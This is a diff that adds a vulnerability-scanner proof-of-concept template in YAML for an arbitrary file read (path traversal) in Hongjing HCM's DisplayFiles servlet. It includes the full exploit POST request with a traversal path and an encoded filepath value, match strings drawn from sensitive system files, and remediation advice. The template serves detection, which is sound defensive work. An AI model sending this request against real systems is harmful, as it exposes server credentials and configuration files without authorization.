@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0173
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /templates/attestation/../../servlet/DisplayFiles
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: filepath=VHmj0PAATTP2HJBPAATTPcyRcHb6hPAATTP2HJFPAATTP59XObqwUZaPAATTP2HJBPAATTP6EvXjT
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+TagStatus: untagged
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景 DisplayFiles任意文件读取
+    Description: |-
+      ```
+      POST /templates/attestation/../../servlet/DisplayFiles HTTP/1.1
+      Host:
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+
+      filepath=VHmj0PAATTP2HJBPAATTPcyRcHb6hPAATTP2HJFPAATTP59XObqwUZaPAATTP2HJBPAATTP6EvXjT
+      ```
+      ![image](https://github.com/wy876/POC/assets/139549762/3466b302-c1fc-42c9-929f-5d35500f13bd)
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：app="HJSOFT-HCM"
+  en:
+    Name: Hongjing DisplayFiles Arbitrary File Read
+    Description: |-
+      ```
+      POST /templates/attestation/../../servlet/DisplayFiles HTTP/1.1
+      Host:
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+
+      filepath=VHmj0PAATTP2HJBPAATTPcyRcHb6hPAATTP2HJFPAATTP59XObqwUZaPAATTP2HJBPAATTP6EvXjT
+      ```
+      ![image](https://github.com/wy876/POC/assets/139549762/3466b302-c1fc-42c9-929f-5d35500f13bd)
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (common sensitive file content signatures (the specific file name could not be identified from the request)) — file content was read out, which is hard evidence.
+      Read-only, no side effects; it does not match when the target normalizes the path or a WAF blocks the request; if the requested file name does not match the signature (e.g., a different file was actually read), adjust Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: app="HJSOFT-HCM"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
